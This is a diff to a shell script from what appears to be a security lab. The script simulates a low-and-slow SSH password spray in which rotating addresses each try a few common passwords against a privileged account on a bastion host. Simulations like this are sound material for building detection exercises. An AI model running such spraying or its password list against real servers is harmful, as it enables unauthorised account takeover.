@@ -1,18 +1,20 @@
 #!/bin/sh
-# Distributed brute force: many addresses, each trying only a few passwords on ONE account,
-# so no single address looks noisy (T1110, a botnet).
+# A botnet: many addresses each try only a few passwords on ONE account (T1110, low-and-slow). R9.
 STEP_TOTAL=1; . /lab/attacks/lib.sh
-target=$(pick 1 bastion web01)
-victim=$(pick 1 deploy admin root)
-bots=$(by_level 3 "$(rand 6 8)" "$(rand 10 12)")
-step "Botnet of $bots addresses guessing '$victim' on $target"
-for b in $(seq "$bots"); do
-    SRC=$(new_ip)
-    for t in $(seq "$(rand 2 3)"); do
-        pw=$(pick 1 123456 password qwerty letmein Welcome1 admin123 changeme P@ssw0rd Summer2025 Spring2026)
-        ssh_try "$target" "$victim" "$pw"
-        say "$SRC: ssh $victim@$target password '$pw' -> denied"
-        nap
+target=$(pick 1 deploy admin root)
+n=$(by_level 6 10 16)
+step "Spraying '$target' on bastion from $n different addresses"
+i=0
+while [ "$i" -lt "$n" ]; do
+    use_ip
+    t=$(rand 2 3); j=0
+    while [ "$j" -lt "$t" ]; do
+        pw=$(pick 1 123456 password Welcome1 Summer2026 Winter2026 Passw0rd! changeme letmein)
+        ssh_try bastion "$target" "$pw"
+        j=$((j + 1)); nap
     done
+    drop_ips
+    i=$((i + 1))
 done
-done_attack "password spray finished"
+say "password spray finished against '$target'"
+done_attack "spray finished"
